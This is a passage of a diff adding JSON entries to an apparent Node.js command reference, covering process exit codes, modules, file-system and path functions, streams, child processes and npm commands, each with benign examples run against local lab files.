+   "sum": "The exit status the process will report to the shell when it ends naturally.",
+   "syntax": "process.exitCode = 2      process.exit([code])",
+   "how": [
+    {
+     "t": "p",
+     "text": "Zero means success; anything else is failure, exactly as in [Pipes](#pipes/control). Setting `process.exitCode` lets pending output and cleanup finish; `process.exit(code)` ends the process at once. An uncaught exception or an unhandled promise rejection exits with status 1.",
+     "line": 1
+    }
+   ],
+   "tags": [
+    "cli",
+    "exit status"
+   ],
+   "see": [
+    "process.argv"
+   ],
+   "flags": [],
+   "examples": [
+    {
+     "kind": "ex",
+     "desc": "Fail with a usage status",
+     "code": "if (process.argv.length < 3) {\n  console.error('usage: node check.js HOST');\n  process.exitCode = 2;\n}",
+     "out": "",
+     "anat": null,
+     "line": 298
+    },
+    {
+     "kind": "pipe",
+     "desc": "Branch in zsh on what the script reported",
+     "code": "node args.js && echo ok || echo \"args.js failed with $?\"",
+     "out": "",
+     "anat": null,
+     "line": 303
+    }
+   ],
+   "gotchas": [],
+   "notes": [],
+   "line": 290
+  },
+  {
+   "t": "cmd",
+   "name": "process.stdout.write()",
+   "cat": "web-node",
+   "os": "node",
+   "sum": "Write text to standard output exactly as given, without the newline and formatting console.log adds.",
+   "syntax": "process.stdout.write(string | Buffer) → boolean      console.error(...) writes to stderr",
+   "how": [
+    {
+     "t": "p",
+     "text": "`process.stdout` is a Writable stream on file descriptor 1. `console.log(x)` formats `x` with `util.inspect` and adds a newline; `write` sends your bytes as they are, which is what you want for machine-readable output such as TSV lines. The return value is `false` when the internal buffer is full: the data is still queued, but a well-behaved producer waits for the `'drain'` event before writing more.",
+     "line": 1
+    }
+   ],
+   "tags": [
+    "streams",
+    "output"
+   ],
+   "see": [
+    "process.stdin",
+    "readline.createInterface()"
+   ],
+   "flags": [],
+   "examples": [
+    {
+     "kind": "ex",
+     "desc": "Print tab-separated rows",
+     "code": "for (const [ip, n] of [['10.0.0.2', 3], ['10.0.0.1', 2]]) process.stdout.write(`${ip}\\t${n}\\n`);",
+     "out": "",
+     "anat": null,
+     "line": 316
+    },
+    {
+     "kind": "pipe",
+     "desc": "Feed Node's TSV output to sort",
+     "code": "node codes.js < ~/lab/access.log | sort -t$'\\t' -k2 -nr | head -3",
+     "out": "",
+     "anat": null,
+     "line": 318
+    }
+   ],
+   "gotchas": [],
+   "notes": [],
+   "line": 308
+  },
+  {
+   "t": "h",
+   "level": 3,
+   "text": "Modules",
+   "id": "ref-modules"
+  },
+  {
+   "t": "cmd",
+   "name": "import (Node ESM)",
+   "cat": "web-node",
+   "os": "node",
+   "sum": "Load an ES module, a CommonJS module, a built-in or an npm package in an ES-module file.",
+   "syntax": "import def, { named } from 'specifier'      const mod = await import('specifier')",
+   "how": [
+    {
+     "t": "p",
+     "text": "Node resolves the specifier in three ways. `node:fs` is a built-in. `./x.js` or `../lib/x.js` is a file relative to the importing module, and the extension is mandatory (no guessing `index.js` as CommonJS does). A bare name such as `express` is a package looked up in `node_modules` folders, walking up from the importing file. All static imports are resolved and loaded before the module body runs, which is why top-level `await` is allowed. `import()` loads on demand and returns a promise.",
+     "line": 1
+    }
+   ],
+   "tags": [
+    "modules",
+    "esm"
+   ],
+   "see": [
+    "require()",
+    "import.meta.dirname"
+   ],
+   "flags": [],
+   "examples": [
+    {
+     "kind": "ex",
+     "desc": "Built-in, package and local file",
+     "code": "import { readFile } from 'node:fs/promises';\nimport express from 'express';\nimport { serviceName } from './lib/netutil.js';",
+     "out": "",
+     "anat": null,
+     "line": 430
+    },
+    {
+     "kind": "ex",
+     "desc": "Choose an implementation at run time",
+     "code": "const { createApp } = await import(process.env.APP === 'http' ? './src/http-app.js' : './src/app.js');",
+     "out": "",
+     "anat": null,
+     "line": 434
+    },
+    {
+     "kind": "pipe",
+     "desc": "List the built-in modules your Node offers, one per line",
+     "code": "node -p \"require('node:module').builtinModules.join('\\n')\" | grep -v '^_' | head -20",
+     "out": "",
+     "anat": null,
+     "line": 436
+    }
+   ],
+   "gotchas": [
+    "`import x from './x'` without `.js` fails with `ERR_MODULE_NOT_FOUND`; CommonJS habits do not carry over."
+   ],
+   "notes": [],
+   "line": 421,
+   "id": "node-import"
+  },
+  {
+   "t": "cmd",
+   "name": "require()",
+   "cat": "web-node",
+   "os": "node",
+   "sum": "Load a CommonJS module synchronously and return its module.exports.",
+   "syntax": "const x = require('specifier')      module.exports = value",
+   "how": [
+    {
+     "t": "p",
+     "text": "`require` resolves the path (trying `.js`, `.json`, `.node` and `index.js` when you leave the extension off), runs the file once inside a function wrapper that provides `require`, `module`, `exports`, `__filename` and `__dirname`, caches the result, and returns `module.exports`. Every later `require` of the same file returns the cached object. It exists only in CommonJS files; in an ES module, use `import`, or create one with `createRequire(import.meta.url)` from `node:module`.",
+     "line": 1
+    }
+   ],
+   "tags": [
+    "modules",
+    "commonjs"
+   ],
+   "see": [
+    "import (Node ESM)"
+   ],
+   "flags": [],
+   "examples": [
+    {
+     "kind": "ex",
+     "desc": "A CommonJS module and its user",
+     "code": "// legacy.cjs\nmodule.exports = { describe: (f) => f.toUpperCase() };\n// main.cjs\nconst { describe } = require('./legacy.cjs');",
+     "out": "",
+     "anat": null,
+     "line": 450
+    },
+    {
+     "kind": "pipe",
+     "desc": "require works in node -e, so it serves quick shell one-liners",
+     "code": "node -e \"const os = require('node:os'); console.log(os.homedir())\" | xargs ls -d",
+     "out": "",
+     "anat": null,
+     "line": 455
+    }
+   ],
+   "gotchas": [],
+   "notes": [],
+   "line": 442
+  },
+  {
+   "t": "cmd",
+   "name": "import.meta.dirname",
+   "cat": "web-node",
+   "os": "node",
+   "sum": "The absolute folder of the current ES module (with import.meta.filename and import.meta.url).",
+   "syntax": "import.meta.dirname    import.meta.filename    new URL('./file', import.meta.url)",
+   "how": [
+    {
+     "t": "p",
+     "text": "ES modules have no `__dirname`. `import.meta.url` is the module's own `file://` URL; Node 20.11 added the plain-path forms `import.meta.dirname` and `import.meta.filename`. Use them to find files that ship next to your code (templates, `public/`, a seed JSON file) independently of the folder the user ran `node` from.",
+     "line": 1
+    }
+   ],
+   "tags": [
+    "modules",
+    "paths"
+   ],
+   "see": [
+    "path.join()",
+    "import (Node ESM)"
+   ],
+   "flags": [],
+   "examples": [
+    {
+     "kind": "ex",
+     "desc": "Serve files from the public folder next to this module",
+     "code": "import path from 'node:path';\nconst PUBLIC = path.join(import.meta.dirname, 'public');",
+     "out": "",
+     "anat": null,
+     "line": 468
+    },
+    {
+     "kind": "pipe",
+     "desc": "Prove it does not depend on the current folder",
+     "code": "cd /tmp && node ~/lab/node/modules.js | tail -1",
+     "out": "",
+     "anat": null,
+     "line": 471
+    }
+   ],
+   "gotchas": [],
+   "notes": [],
+   "line": 460
+  },
+  {
+   "t": "h",
+   "level": 3,
+   "text": "Files, paths and the operating system",
+   "id": "ref-fs"
+  },
+  {
+   "t": "cmd",
+   "name": "fs.readFile()",
+   "cat": "web-node",
+   "os": "node",
+   "sum": "Read a whole file into memory, as a Buffer or, with an encoding, a string.",
+   "syntax": "await readFile(path, 'utf8')      // import { readFile } from 'node:fs/promises'",
+   "how": [
+    {
+     "t": "p",
+     "text": "The promise version runs the read on libuv's thread pool and resolves when the whole file is in memory. Without an encoding you get a `Buffer` of raw bytes; with `'utf8'` you get a string. Relative paths resolve against `process.cwd()`. For files larger than you want in memory, or to start processing before the end arrives, use `createReadStream`.",
+     "line": 1
+    }
+   ],
+   "tags": [
+    "files",
+    "async"
+   ],
+   "see": [
+    "fs.writeFile()",
+    "fs.createReadStream()"
+   ],
+   "flags": [],
+   "examples": [
+    {
+     "kind": "ex",
+     "desc": "Read and parse JSON that lives next to the script",
+     "code": "import { readFile } from 'node:fs/promises';\nconst pkg = JSON.parse(await readFile(new URL('./package.json', import.meta.url), 'utf8'));\nconsole.log(pkg.name);",
+     "out": "",
+     "anat": null,
+     "line": 544
+    },
+    {
+     "kind": "pipe",
+     "desc": "Count the lines of a log from zsh",
+     "code": "node -e \"require('node:fs/promises').readFile(process.argv[1], 'utf8').then((t) => console.log(t.split('\\n').length - 1))\" ~/lab/access.log",
+     "out": "",
+     "anat": null,
+     "line": 548
+    }
+   ],
+   "gotchas": [
+    "`JSON.parse(await readFile(p))` without `'utf8'` works by accident (the Buffer is converted with `toString()`), but `text.split` on a Buffer does not exist. Always pass the encoding for text."
+   ],
+   "notes": [],
+   "line": 536
+  },
+  {
+   "t": "cmd",
+   "name": "fs.writeFile()",
+   "cat": "web-node",
+   "os": "node",
+   "sum": "Create a file or replace its contents with a string or Buffer.",
+   "syntax": "await writeFile(path, data, { encoding: 'utf8', flag: 'w' })",
+   "how": [
+    {
+     "t": "p",
+     "text": "Opens the file for writing (creating it, truncating it), writes everything, closes it. The parent folder must exist (`mkdir` first). A crash halfway leaves a truncated file, so data you cannot lose is written to a temporary file and then `rename`d over the original, which is atomic on the same volume: readers see the old file or the new one, never half of one. The [Capstone: a LAN Dashboard](#web-capstone) will store its data the same way.",
+     "line": 1
+    }
+   ],
+   "tags": [
+    "files",
+    "async"
+   ],
+   "see": [
+    "fs.readFile()"
+   ],
+   "flags": [],
+   "examples": [
+    {
+     "kind": "ex",
+     "desc": "Save JSON with a trailing newline",
+     "code": "import { writeFile } from 'node:fs/promises';\nawait writeFile('out/hosts.json', JSON.stringify({ hosts: ['router', 'pi'] }, null, 2) + '\\n');",
+     "out": "",
+     "anat": null,
+     "line": 562
+    },
+    {
+     "kind": "pipe",
+     "desc": "Write what a pipeline produces, from inside Node",
+     "code": "node codes.js < ~/lab/access.log | node -e \"let s = ''; process.stdin.on('data', (c) => (s += c)).on('end', () => require('node:fs').writeFileSync('codes.tsv', s))\"",
+     "out": "",
+     "anat": null,
+     "line": 565
+    }
+   ],
+   "gotchas": [],
+   "notes": [],
+   "line": 554
+  },
+  {
+   "t": "cmd",
+   "name": "fs.readdir()",
+   "cat": "web-node",
+   "os": "node",
+   "sum": "List the entries of a directory, optionally with their types.",
+   "syntax": "await readdir(path, { withFileTypes: true, recursive: false })",
+   "how": [
+    {
+     "t": "p",
+     "text": "Returns names in no guaranteed order (sort them yourself). With `withFileTypes: true` you get `Dirent` objects with `name`, `isFile()`, `isDirectory()` and `isSymbolicLink()`, which saves a `stat` per entry. `recursive: true` (Node 20+) walks the whole tree and returns relative paths.",
+     "line": 1
+    }
+   ],
+   "tags": [
+    "files",
+    "directories"
+   ],
+   "see": [
+    "fs.stat()",
+    "path.join()"
+   ],
+   "flags": [],
+   "examples": [
+    {
+     "kind": "ex",
+     "desc": "Every .log file under ~/lab, recursively",
+     "code": "import { readdir } from 'node:fs/promises';\nimport os from 'node:os';\nconst all = await readdir(`${os.homedir()}/lab`, { recursive: true });\nconsole.log(all.filter((p) => p.endsWith('.log')).sort());",
+     "out": "",
+     "anat": null,
+     "line": 578
+    },
+    {
+     "kind": "pipe",
+     "desc": "Turn the list into lines for other tools",
+     "code": "node -e \"require('node:fs').readdirSync(process.argv[1]).forEach((f) => console.log(f))\" ~/lab/data | grep -c log",
+     "out": "",
+     "anat": null,
+     "line": 583
+    }
+   ],
+   "gotchas": [],
+   "notes": [],
+   "line": 570
+  },
+  {
+   "t": "cmd",
+   "name": "fs.stat()",
+   "cat": "web-node",
+   "os": "node",
+   "sum": "Get size, timestamps, permissions and type of a file or directory.",
+   "syntax": "const info = await stat(path)    info.size  info.mtime  info.isFile()  info.mode",
+   "how": [
+    {
+     "t": "p",
+     "text": "Wraps the `stat(2)` system call, the same data `stat -f` and `ls -l` show. `size` is in bytes, `mtime` a `Date`, `mode` the permission bits (`(info.mode & 0o777).toString(8)` gives `'644'`). `lstat` reports on a symlink itself instead of its target. A missing path rejects with `ENOENT`, which makes `stat` the usual \"does it exist\" test.",
+     "line": 1
+    }
+   ],
+   "tags": [
+    "files",
+    "metadata"
+   ],
+   "see": [
+    "fs.readdir()"
+   ],
+   "flags": [],
+   "examples": [
+    {
+     "kind": "ex",
+     "desc": "Exists, and how big?",
+     "code": "import { stat } from 'node:fs/promises';\ntry {\n  const info = await stat('/Users/you/lab/access.log');\n  console.log(info.size, (info.mode & 0o777).toString(8));\n} catch (err) {\n  if (err.code === 'ENOENT') console.log('missing'); else throw err;\n}",
+     "out": "",
+     "anat": null,
+     "line": 596
+    },
+    {
+     "kind": "pipe",
+     "desc": "Compare with what the shell says",
+     "code": "node -p \"require('node:fs').statSync(process.argv[1]).size\" ~/lab/access.log; stat -f %z ~/lab/access.log",
+     "out": "",
+     "anat": null,
+     "line": 604
+    }
+   ],
+   "gotchas": [],
+   "notes": [],
+   "line": 588
+  },
+  {
+   "t": "cmd",
+   "name": "path.join()",
+   "cat": "web-node",
+   "os": "node",
+   "sum": "Join path segments with the right separator and normalise . and .. (path.resolve makes the result absolute).",
+   "syntax": "path.join(...segments)    path.resolve(...segments)    path.basename(p, ext)    path.extname(p)    path.relative(from, to)",
+   "how": [
+    {
+     "t": "p",
+     "text": "`join` concatenates with `/`, collapses duplicate slashes and resolves `.` and `..` textually, without touching the disk. `resolve` works right to left until it has an absolute path, prefixing `process.cwd()` if needed. Because `..` is resolved, joining user input onto a base folder can climb out of it: `path.join('/srv/public', '../app.js')` is `/srv/app.js`. Always check the result still starts with the base folder, as the [static server](#node-servers/the-server) in the next chapter does.",
+     "line": 1
+    }
+   ],
+   "tags": [
+    "paths"
+   ],
+   "see": [
+    "import.meta.dirname",
+    "fs.readFile()"
+   ],
+   "flags": [],
+   "examples": [
+    {
+     "kind": "ex",
+     "desc": "Build, inspect and resolve paths",
+     "code": "import path from 'node:path';\nconsole.log(path.join('/Users/you/lab', 'data', '..', 'access.log'));\nconsole.log(path.basename('/Users/you/lab/access.log', '.log'), path.extname('report-2026-09.csv'));",
+     "out": "",
+     "anat": null,
+     "line": 617
+    },
+    {
+     "kind": "pipe",
+     "desc": "Print the absolute path of every argument",
+     "code": "node -e \"process.argv.slice(1).forEach((p) => console.log(require('node:path').resolve(p)))\" access.log data | xargs ls -ld",
+     "out": "",
+     "anat": null,
+     "line": 621
+    }
+   ],
+   "gotchas": [],
+   "notes": [],
+   "line": 609
+  },
+  {
+   "t": "cmd",
+   "name": "node:os",
+   "cat": "web-node",
+   "os": "node",
+   "sum": "Facts about the machine: hostname, user, home folder, CPUs, memory, network interfaces.",
+   "syntax": "os.hostname()  os.homedir()  os.userInfo()  os.cpus()  os.totalmem()  os.freemem()  os.networkInterfaces()  os.platform()",
+   "how": [
+    {
+     "t": "p",
+     "text": "Thin wrappers over system calls, returning plain values. `os.networkInterfaces()` returns an object keyed by interface name (`lo0`, `en0`, `utun3`), each an array of `{ address, netmask, family, mac, internal, cidr }`: the same data as `ifconfig` from [Your local network](#net-local), already parsed.",
+     "line": 1
+    }
+   ],
+   "tags": [
+    "system"
+   ],
+   "see": [
+    "process.env"
+   ],
+   "flags": [],
+   "examples": [
+    {
+     "kind": "ex",
+     "desc": "Your LAN addresses, without parsing ifconfig",
+     "code": "import os from 'node:os';\nfor (const [name, addrs] of Object.entries(os.networkInterfaces())) {\n  for (const a of addrs) if (a.family === 'IPv4' && !a.internal) console.log(name, a.cidr, a.mac);\n}",
+     "out": "",
+     "anat": null,
+     "line": 635
+    },
+    {
+     "kind": "pipe",
+     "desc": "Compare Node's view with ipconfig for the Wi-Fi interface",
+     "code": "node -p \"os.networkInterfaces().en0?.find((a) => a.family === 'IPv4')?.address\"; ipconfig getifaddr en0",
+     "out": "",
+     "anat": null,
+     "line": 640
+    }
+   ],
+   "gotchas": [],
+   "notes": [],
+   "line": 626,
+   "id": "node-os"
+  },
+  {
+   "t": "h",
+   "level": 3,
+   "text": "Streams",
+   "id": "ref-streams"
+  },
+  {
+   "t": "cmd",
+   "name": "readline.createInterface()",
+   "cat": "web-node",
+   "os": "node",
+   "sum": "Split a Readable stream (stdin, a file) into whole lines you can loop over.",
+   "syntax": "for await (const line of readline.createInterface({ input, crlfDelay: Infinity })) { ... }",
+   "how": [
+    {
+     "t": "p",
+     "text": "Buffers incoming chunks, cuts them at newlines and emits one `'line'` event per line, without the newline; the interface is also async-iterable, so `for await` reads one line at a time and pauses the input while your loop body runs. `crlfDelay: Infinity` treats `\\r\\n` as one line break even when the two bytes arrive in different chunks, which matters for logs from Windows or network devices.",
+     "line": 1
+    }
+   ],
+   "tags": [
+    "streams",
+    "lines",
+    "stdin"
+   ],
+   "see": [
+    "process.stdout.write()",
+    "fs.createReadStream()"
+   ],
+   "flags": [],
+   "examples": [
+    {
+     "kind": "ex",
+     "desc": "Number the lines of a file",
+     "code": "import readline from 'node:readline';\nimport { createReadStream } from 'node:fs';\nlet n = 0;\nfor await (const line of readline.createInterface({ input: createReadStream('/Users/you/lab/notes.txt'), crlfDelay: Infinity })) {\n  console.log(String(++n).padStart(3), line);\n}",
+     "out": "",
+     "anat": null,
+     "line": 829
+    },
+    {
+     "kind": "pipe",
+     "desc": "Count requests per status code in a pipeline",
+     "code": "cat ~/lab/access.log | node codes.js | sort -t$'\\t' -k2 -nr | head -3",
+     "out": "",
+     "anat": null,
+     "line": 836
+    }
+   ],
+   "gotchas": [],
+   "notes": [],
+   "line": 821
+  },
+  {
+   "t": "cmd",
+   "name": "fs.createReadStream()",
+   "cat": "web-node",
+   "os": "node",
+   "sum": "Open a file as a Readable stream that delivers it in chunks (64 KB by default).",
+   "syntax": "createReadStream(path, { encoding, start, end, highWaterMark })      // from 'node:fs'",
+   "how": [
+    {
+     "t": "p",
+     "text": "Opens the file and reads it chunk by chunk as the consumer asks for data, so memory stays at one chunk however big the file is. `start` and `end` (byte offsets, inclusive) read a slice, which is how a server answers a `Range` request. Missing files are reported as an `'error'` event, not a throw, so use it inside `pipeline` or attach a handler.",
+     "line": 1
+    }
+   ],
+   "tags": [
+    "streams",
+    "files"
+   ],
+   "see": [
+    "stream.pipeline()",
+    "readline.createInterface()"
+   ],
+   "flags": [],
+   "examples": [
+    {
+     "kind": "ex",
+     "desc": "Send a file as an HTTP response body",
+     "code": "import { createReadStream } from 'node:fs';\nimport http from 'node:http';\nhttp.createServer((req, res) => {\n  res.writeHead(200, { 'Content-Type': 'text/plain; charset=utf-8' });\n  createReadStream('/Users/you/lab/access.log').pipe(res);\n}).listen(3000, '127.0.0.1');",
+     "out": "",
+     "anat": null,
+     "line": 849
+    },
+    {
+     "kind": "pipe",
+     "desc": "Stream a file to stdout and keep using shell tools",
+     "code": "node -e \"require('node:fs').createReadStream(process.argv[1]).pipe(process.stdout)\" ~/lab/access.log | grep -c ' 404 '",
+     "out": "",
+     "anat": null,
+     "line": 856
+    }
+   ],
+   "gotchas": [],
+   "notes": [],
+   "line": 841
+  },
+  {
+   "t": "cmd",
+   "name": "stream.pipeline()",
+   "cat": "web-node",
+   "os": "node",
+   "sum": "Connect a chain of streams, propagate errors from any stage and clean up all of them.",
+   "syntax": "await pipeline(source, ...transforms, destination)      // from 'node:stream/promises'",
+   "how": [
+    {
+     "t": "p",
+     "text": "The `.pipe()` method connects two streams but does not forward errors and leaves the others open when one fails, leaking file descriptors. `pipeline` wires every stage, destroys all streams on the first error and settles one promise with the outcome. Stages may also be async generator functions, which makes an ad-hoc Transform a few lines long.",
+     "line": 1
+    }
+   ],
+   "tags": [
+    "streams",
+    "back-pressure"
+   ],
+   "see": [
+    "fs.createReadStream()",
+    "EventEmitter"
+   ],
+   "flags": [],
+   "examples": [
+    {
+     "kind": "ex",
+     "desc": "Uppercase a file with a generator stage",
+     "code": "import { pipeline } from 'node:stream/promises';\nimport { createReadStream, createWriteStream } from 'node:fs';\nawait pipeline(\n  createReadStream('/Users/you/lab/notes.txt', 'utf8'),\n  async function* (source) { for await (const chunk of source) yield chunk.toUpperCase(); },\n  createWriteStream('notes-upper.txt'),\n);",
+     "out": "",
+     "anat": null,
+     "line": 869
+    },
+    {
+     "kind": "pipe",
+     "desc": "Compress from stdin to stdout, like gzip in a pipeline",
+     "code": "cat ~/lab/access.log | node -e \"require('node:stream').pipeline(process.stdin, require('node:zlib').createGzip(), process.stdout, (e) => e && console.error(e))\" | gunzip | wc -l",
+     "out": "",
+     "anat": null,
+     "line": 877
+    }
+   ],
+   "gotchas": [],
+   "notes": [],
+   "line": 861
+  },
+  {
+   "t": "h",
+   "level": 3,
+   "text": "Child processes",
+   "id": "ref-child"
+  },
+  {
+   "t": "cmd",
+   "name": "child_process.execFile()",
+   "cat": "web-node",
+   "os": "node",
+   "sum": "Run a program with an argument array, no shell, and collect its stdout and stderr.",
+   "syntax": "execFile(file, args, { timeout, maxBuffer, cwd, env }, callback)      const { stdout } = await promisify(execFile)(file, args)",
+   "how": [
+    {
+     "t": "p",
+     "text": "Node forks and executes `file` directly, looking it up on `PATH`, with `args` as the exact argument vector. No shell parses anything, so spaces, quotes, `;` and `$()` in an argument are just characters. Output is buffered in memory (1 MB `maxBuffer` by default) and handed over when the process exits; a non-zero exit status rejects the promise with `err.code` set to that status, and `timeout` kills a hung child.",
+     "line": 1
+    }
+   ],
+   "tags": [
+    "processes",
+    "safe"
+   ],
+   "see": [
+    "child_process.exec()",
+    "child_process.spawn()"
+   ],
+   "flags": [],
+   "examples": [
+    {
+     "kind": "ex",
+     "desc": "Ping one host safely on macOS (-c count, -t whole-run timeout in seconds)",
+     "code": "import { execFile } from 'node:child_process';\nimport { promisify } from 'node:util';\nconst run = promisify(execFile);\nconst { stdout } = await run('ping', ['-c', '1', '-t', '2', '192.168.1.1'], { timeout: 5000 });\nconsole.log(stdout.split('\\n').find((l) => l.includes('time=')));",
+     "out": "",
+     "anat": null,
+     "line": 937
+    },
+    {
+     "kind": "pipe",
+     "desc": "Let Node run ls with an argument array and count what it printed",
+     "code": "node -e \"require('node:child_process').execFile('ls', ['-1', process.argv[1]], (e, out) => process.stdout.write(out ?? ''))\" ~/lab | wc -l",
+     "out": "",
+     "anat": null,
+     "line": 943
+    }
+   ],
+   "gotchas": [
+    "`execFile` cannot run shell syntax: `execFile('ls *.log')` looks for a program literally named `ls *.log`."
+   ],
+   "notes": [],
+   "line": 929
+  },
+  {
+   "t": "cmd",
+   "name": "child_process.exec()",
+   "cat": "web-node",
+   "os": "node",
+   "sum": "Run a command string through /bin/sh and collect its output; never with untrusted data.",
+   "syntax": "exec(command, { timeout, cwd }, callback)      const { stdout } = await promisify(exec)(command)",
+   "how": [
+    {
+     "t": "p",
+     "text": "Spawns `/bin/sh -c command`, so the string can use pipes, globs, redirection and variables. That power is the danger: anything interpolated into the string is parsed as shell code. Use it only for fixed strings you wrote yourself.",
+     "line": 1
+    }
+   ],
+   "tags": [
+    "processes",
+    "shell",
+    "danger"
+   ],
+   "see": [
+    "child_process.execFile()"
+   ],
+   "flags": [],
+   "examples": [
+    {
+     "kind": "ex",
+     "desc": "A fixed pipeline you wrote yourself",
+     "code": "import { exec } from 'node:child_process';\nimport { promisify } from 'node:util';\nconst { stdout } = await promisify(exec)(\"netstat -an -p tcp | grep -c LISTEN\");\nconsole.log(`${stdout.trim()} listening TCP sockets`);",
+     "out": "",
+     "anat": null,
+     "line": 957
+    },
+    {
+     "kind": "pipe",
+     "desc": "Compare its output with the same pipeline typed in zsh",
+     "code": "echo \"$(netstat -an -p tcp | grep -c LISTEN) listening TCP sockets\"",
+     "out": "",
+     "anat": null,
+     "line": 962
+    }
+   ],
+   "gotchas": [],
+   "notes": [],
+   "line": 949
+  },
+  {
+   "t": "cmd",
+   "name": "child_process.spawn()",
+   "cat": "web-node",
+   "os": "node",
+   "sum": "Start a program and talk to it through streams, for long-running or large-output processes.",
+   "syntax": "const child = spawn(cmd, args, { stdio, cwd, env })    child.stdout.on('data')    child.on('close', (code) => ...)",
+   "how": [
+    {
+     "t": "p",
+     "text": "Like `execFile`, no shell by default and an argument array, but nothing is buffered: `child.stdout` and `child.stderr` are Readable streams and `child.stdin` is Writable, so you can process `ping` output line by line while it runs, or feed a program gigabytes of input. `stdio: 'inherit'` connects the child to your terminal directly. Listen for `'error'` (program not found) and `'close'` (exit code).",
+     "line": 1
+    }
+   ],
+   "tags": [
+    "processes",
+    "streams"
+   ],
+   "see": [
+    "child_process.execFile()",
+    "readline.createInterface()"
+   ],
+   "flags": [],
+   "examples": [
+    {
+     "kind": "ex",
+     "desc": "Stream ping output line by line",
+     "code": "import { spawn } from 'node:child_process';\nimport readline from 'node:readline';\nconst ping = spawn('ping', ['-c', '3', '192.168.1.1']);\nping.on('error', (err) => console.error('cannot start ping:', err.message));\nfor await (const line of readline.createInterface({ input: ping.stdout })) {\n  if (line.includes('time=')) console.log('reply', line.split('time=')[1]);\n}",
+     "out": "",
+     "anat": null,
+     "line": 975
+    },
+    {
+     "kind": "pipe",
+     "desc": "Use a spawned child as one stage of a Node-side pipeline",
+     "code": "node -e \"const c = require('node:child_process').spawn('sort', ['-u']); c.stdout.pipe(process.stdout); c.stdin.end('pi\\nnas\\npi\\n')\" | wc -l",
+     "out": "",
+     "anat": null,
+     "line": 983
+    }
+   ],
+   "gotchas": [],
+   "notes": [],
+   "line": 967
+  },
+  {
+   "t": "h",
+   "level": 3,
+   "text": "npm",
+   "id": "ref-npm"
+  },
+  {
+   "t": "cmd",
+   "name": "npm init",
+   "cat": "web-npm",
+   "os": "node",
+   "sum": "Create a package.json for a new project (-y accepts every default).",
+   "syntax": "npm init [-y]      npm init <initializer>   (runs create-<initializer>)",
+   "how": [
+    {
+     "t": "p",
+     "text": "Writes `package.json` in the current folder, taking the name from the folder. Interactive mode asks for each field; `-y` takes the defaults. `npm init vite` and similar forms download and run a project generator named `create-vite`. Edit the result with `npm pkg set` or by hand.",
+     "line": 1
+    }
+   ],
+   "tags": [
+    "package.json",
+    "project"
+   ],
+   "see": [
+    "npm pkg",
+    "npm install"
+   ],
+   "flags": [],
+   "examples": [
+    {
+     "kind": "ex",
+     "desc": "Start an ES-module project",
+     "code": "mkdir -p ~/lab/api && cd ~/lab/api && npm init -y && npm pkg set type=module",
+     "out": "",
+     "anat": null,
+     "line": 1477
+    },
+    {
+     "kind": "pipe",
+     "desc": "Read back one field with npm pkg and use it in the shell",
+     "code": "echo \"project $(npm pkg get name | tr -d '\"') is ready\"",
+     "out": "",
+     "anat": null,
+     "line": 1479
+    }
+   ],
+   "gotchas": [],
+   "notes": [],
+   "line": 1469
+  },
+  {
+   "t": "cmd",
+   "name": "npm pkg",
+   "cat": "web-npm",
+   "os": "node",
+   "sum": "Read or change package.json fields from the command line.",
+   "syntax": "npm pkg get [field...]      npm pkg set field=value ...      npm pkg delete field",
+   "how": [
+    {
+     "t": "p",
+     "text": "Edits the JSON safely (no broken commas) and keeps the formatting. Nested fields use dots (`scripts.test`), and values are strings unless you pass `--json`.",
+     "line": 1
+    }
+   ],
+   "tags": [
+    "package.json"
+   ],
+   "see": [
+    "npm init"
+   ],
+   "flags": [],
+   "examples": [
+    {
+     "kind": "ex",
+     "desc": "Switch to ES modules and add scripts",
+     "code": "npm pkg set type=module scripts.start=\"node server.js\" scripts.test=\"node --test\"",
+     "out": "",
+     "anat": null,
+     "line": 1492
+    },
+    {
+     "kind": "pipe",
+     "desc": "Feed package.json data to jq",
+     "code": "npm pkg get dependencies | jq -r 'keys[]'",
+     "out": "",
+     "anat": null,
+     "line": 1494
+    }
+   ],
+   "gotchas": [],
+   "notes": [],
+   "line": 1484
+  },
+  {
+   "t": "cmd",
+   "name": "npm install",
+   "cat": "web-npm",
+   "os": "node",
+   "sum": "Install a package (and record it), or install everything package.json and the lockfile list.",
+   "syntax": "npm install [pkg[@range]] [-D] [-g] [--ignore-scripts]      npm i",
+   "how": [
+    {
+     "t": "p",
+     "text": "With a name, npm resolves the newest version that matches (or the range you give, `express@5`), downloads the whole dependency tree into `node_modules`, adds the package to `dependencies` (`-D` puts it in `devDependencies`) and updates `package-lock.json`. Without a name, it installs what the lockfile records, adjusting the lockfile only if `package.json` changed.",
+     "line": 1
+    }
+   ],
+   "tags": [
+    "dependencies",
+    "lockfile"
+   ],
+   "see": [
+    "npm ci",
+    "npx"
+   ],
+   "flags": [
+    {
+     "f": "-D",
+     "d": "save to devDependencies (development-only tools)"
+    },
+    {
+     "f": "-E",
+     "d": "save the exact version instead of a ^ range"
+    },
+    {
+     "f": "-g",
+     "d": "global install of a command-line tool"
+    },
+    {
+     "f": "--ignore-scripts",
+     "d": "do not run install scripts from packages"
+    }
+   ],
+   "examples": [
+    {
+     "kind": "ex",
+     "desc": "A run-time dependency and a development tool",
+     "code": "npm install express\nnpm install -D prettier",
+     "out": "",
+     "anat": null,
+     "line": 1511
+    },
+    {
+     "kind": "pipe",
+     "desc": "Check what got installed at the top level",
+     "code": "npm ls --depth=0 | tail -n +2",
+     "out": "",
+     "anat": null,
+     "line": 1514
+    }
+   ],
+   "gotchas": [
+    "Never commit `node_modules`. Commit `package.json` and `package-lock.json`; anyone can recreate the folder with `npm ci`."
+   ],
+   "notes": [],
+   "line": 1499
+  },
+  {
+   "t": "cmd",
+   "name": "npm ci",
+   "cat": "web-npm",
+   "os": "node",
+   "sum": "Delete node_modules and install exactly what package-lock.json records, failing if it disagrees with package.json.",
+   "syntax": "npm ci [--omit=dev]",
+   "how": [
+    {
+     "t": "p",
+     "text": "Made for fresh clones, servers and CI: it never changes the lockfile, refuses to run if `package.json` and the lock disagree, and starts from an empty `node_modules`, so every machine gets the identical tree with verified hashes. `--omit=dev` skips devDependencies for a production install.",
+     "line": 1
+    }
+   ],
+   "tags": [
+    "dependencies",
+    "reproducible"
+   ],
+   "see": [
+    "npm install"
+   ],
+   "flags": [],
+   "examples": [
+    {
+     "kind": "ex",
+     "desc": "Set up a cloned project",
+     "code": "cd ~/lab/dashboard && npm ci && npm test",
+     "out": "",
+     "anat": null,
+     "line": 1528
+    },
+    {
+     "kind": "pipe",
+     "desc": "Prove the install is reproducible: the tree listing is the same everywhere",
+     "code": "npm ci --silent && npm ls --all | shasum -a 256",
